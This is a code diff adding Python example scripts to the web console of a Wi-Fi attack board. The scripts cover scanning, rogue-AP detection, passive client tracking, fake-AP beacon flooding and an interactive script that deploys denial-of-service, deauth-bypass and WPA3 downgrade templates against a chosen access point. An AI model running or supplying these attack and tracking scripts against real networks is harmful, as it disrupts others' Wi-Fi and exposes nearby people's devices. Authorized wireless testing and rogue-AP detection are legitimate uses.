@@ -345,11 +345,15 @@ serial.addEventListener("error", (event) => writeConsole(`[serial error: ${event
 const EXAMPLES = {
   "Starter": STARTER_SCRIPT,
   "Scan / recon": `from device import dev
+CHANNELS = [1, 6, 11]
+DWELL_MS = 1500                          # time spent listening on EACH channel
+total_ms = DWELL_MS * len(CHANNELS)      # dev.scan splits its ms budget evenly across the channels
 dev.connect(); print(dev.handshake())
-aps = dev.scan(ms=4000, channels=[1,6,11])
+print(f"Scanning {CHANNELS}: {DWELL_MS} ms/channel -> {total_ms/1000:.1f} s total")
+aps = dev.scan(ms=total_ms, channels=CHANNELS)
 for ap in sorted(aps, key=lambda a: a['rssi'], reverse=True):
     print(f"{ap['bssid']}  ch{ap['channel']:>2}  {ap['rssi']:>4} dBm  {ap.get('ssid','')}")
-print(len(aps), "APs")
+print(f"{len(aps)} APs found in {total_ms/1000:.1f} s ({DWELL_MS} ms/channel x {len(CHANNELS)} channels)")
 `,
   "Beacon swarm + join capture": `# Flood these SSIDs as fake APs; print any client that tries to join one.
 # Edit SSIDS freely — this IS the beacon list (adapted from CatGotYourPassword).
@@ -372,8 +376,9 @@ SSIDS = [
     "Wendys_Guest", "WlanVPN", "admin-guest", "att-wifi", "attwifi",
 ]
 dev.connect(); dev.set_channel(6)
-frames = [motoko.beacon(s, motoko.swarm_bssid(i), channel=6) for i, s in enumerate(SSIDS)]
-bssid2ssid = {motoko.swarm_bssid(i): s for i, s in enumerate(SSIDS)}
+bssid = lambda i: "02:00:ca:fe:00:%02x" % i          # fake-AP MAC per SSID (edit the scheme freely)
+frames = [motoko.beacon(s, bssid(i), channel=6) for i, s in enumerate(SSIDS)]
+bssid2ssid = {bssid(i): s for i, s in enumerate(SSIDS)}
 print(f"Swarming {len(SSIDS)} SSIDs on ch6 + watching for clients. Stop to end.")
 print("(demo mode fakes one client joining; a real board prints actual clients)")
 seen = set()
@@ -454,8 +459,14 @@ while True:
   "Auto (scan -> target -> attack)": `# Scan, pick a target, deploy a template, confirm activity. Authorized RF only.
 from device import dev
 import motoko
+CHANNELS  = [1, 6, 11]
+DWELL_MS  = 1500                                   # per channel; total = DWELL_MS * len(CHANNELS)
+TEMPLATES = ["vanhoef_csa", "vanhoef_quiet", "vanhoef_deauth_bypass", "vanhoef_sae_downgrade",
+             "vanhoef_tim_drain", "vanhoef_power", "vanhoef_ht_dos", "karma"]   # menu — edit freely
+VICTIM    = "ff:ff:ff:ff:ff:ff"                    # for directed templates (fake_eapol/ps_spoof/airsnitch)
+COUNT, BURST = 60, 2                               # frames per target, copies per frame
 dev.connect(); dev.handshake()
-aps = sorted(dev.scan(ms=4000, channels=[1,6,11]), key=lambda a: a['rssi'], reverse=True)
+aps = sorted(dev.scan(ms=DWELL_MS*len(CHANNELS), channels=CHANNELS), key=lambda a: a['rssi'], reverse=True)
 if not aps:
     print("No APs found.")
 else:
@@ -463,13 +474,76 @@ else:
         print(f"{i:2}  {a['bssid']}  ch{a['channel']:>2}  {a['rssi']:>4} dBm  {a.get('ssid','')}")
     idx = int(dev.prompt("Target # ?") or "0")
     tgt = aps[idx]
-    name = dev.prompt("Template? (csa/quiet/deauth_bypass/sae_downgrade)") or "csa"
+    name = dev.prompt("Template? " + " / ".join(TEMPLATES)) or TEMPLATES[0]
     tmpl = name if name in motoko.TEMPLATES else "vanhoef_" + name
     target = {"bssid": tgt['bssid'], "ssid": tgt.get('ssid',''), "channel": tgt['channel']}
     print(f"Deploying {tmpl} against {tgt.get('ssid','')} {tgt['bssid']} ch{tgt['channel']} ...")
-    hexf = dev.run_template(tmpl, target=target, count=60, burst=2)
+    hexf = dev.run_template(tmpl, target=target, victim={"mac": VICTIM}, count=COUNT, burst=BURST)
     print("on air:", hexf[:48], "...")
     print(len(dev.recv(2000)), "frames seen on the channel after")
+`,
+  "Client hunter (who's connected)": `# Find APs + clients; tag each with its vendor (OUI) and whether a client is
+# CONNECTED to an AP or just PROBING (unassociated). Passive — nothing is transmitted.
+from device import dev
+import motoko
+CHANNELS = [1, 6, 11]
+DWELL_MS = 2500                                    # listen per channel
+dev.connect()
+aps = {}       # bssid -> ssid
+clients = {}   # mac  -> {"bssid": set(), "probes": set()}
+print(f"Hunting on {CHANNELS}, {DWELL_MS} ms each ...")
+for ch in CHANNELS:
+    dev.set_channel(ch)
+    for fr in dev.recv(DWELL_MS):
+        p = motoko.parse(fr['hex']); ty, st = p.get('type'), p.get('subtype')
+        if ty == 0 and st in (8, 5):                          # beacon / probe-resp = an AP
+            aps[p['addr3']] = p.get('ssid', '')
+        elif ty == 0 and st == 4:                             # probe request = a client looking around
+            c = clients.setdefault(p['addr2'], {"bssid": set(), "probes": set()})
+            if p.get('ssid'): c['probes'].add(p['ssid'])
+        elif ty == 2:                                         # data = a client talking to an AP
+            bss = p.get('addr3')
+            for a in (p.get('addr1'), p.get('addr2')):
+                if a and a != bss and a != 'ff:ff:ff:ff:ff:ff':
+                    clients.setdefault(a, {"bssid": set(), "probes": set()})
+                    if bss and bss != 'ff:ff:ff:ff:ff:ff': clients[a]['bssid'].add(bss)
+print("")
+print(f"=== APs ({len(aps)}) ===")
+for b, s in sorted(aps.items()):
+    print(f"  {b}  [{motoko.vendor(b)}]  {s}")
+print("")
+print(f"=== Clients ({len(clients)}) ===")
+for mac, c in sorted(clients.items()):
+    if c['bssid']:
+        for b in c['bssid']:
+            print(f"  {mac} [{motoko.vendor(mac)}]  CONNECTED -> {b} [{motoko.vendor(b)}] {aps.get(b,'?')}")
+    else:
+        pr = ', '.join(sorted(c['probes'])[:3]) or '(broadcast probe)'
+        print(f"  {mac} [{motoko.vendor(mac)}]  PROBING for {pr}")
+`,
+  "Org network watch": `# Alert whenever an AP answers for one of YOUR org's SSIDs — real or rogue/evil-twin.
+# Actively probes for each name + passively catches beacons/probe-responses.
+from device import dev
+import motoko
+ORG_SSIDS = ["MOTOKO-LAB", "CoffeeShop", "Acme-Corp", "Acme-Guest"]   # <- your org's Wi-Fi names
+CHANNELS  = [1, 6, 11]
+DWELL_MS  = 1500                                                      # per channel
+SRC       = "02:00:de:ad:be:02"                                       # MAC our probes come from
+want = set(ORG_SSIDS)
+print(f"Watching for {len(ORG_SSIDS)} org SSIDs across {CHANNELS}. Stop to end.")
+seen = set()
+while True:
+    for ch in CHANNELS:
+        dev.set_channel(ch)
+        for s in ORG_SSIDS:
+            dev.inject(motoko.probe_req(s, SRC))                     # flush hidden/quiet APs
+        for fr in dev.recv(DWELL_MS):
+            p = motoko.parse(fr['hex'])
+            if p.get('subtype') in (5, 8) and p.get('ssid') in want:  # probe-resp or beacon for an org SSID
+                b = p['addr3']; key = (b, p['ssid'])
+                if key not in seen:
+                    seen.add(key)
+                    print(f"[RESPONDER] '{p['ssid']}' <- {b} [{motoko.vendor(b)}] ch{fr['channel']} ({fr['rssi']} dBm)")
 `,
   "QR generator + probe watch": `# Make a Wi-Fi QR (with the hidden-network flag), print it, then watch for probes to that SSID.
 # QR is rendered offline by dev.qr() — no micropip, no internet.
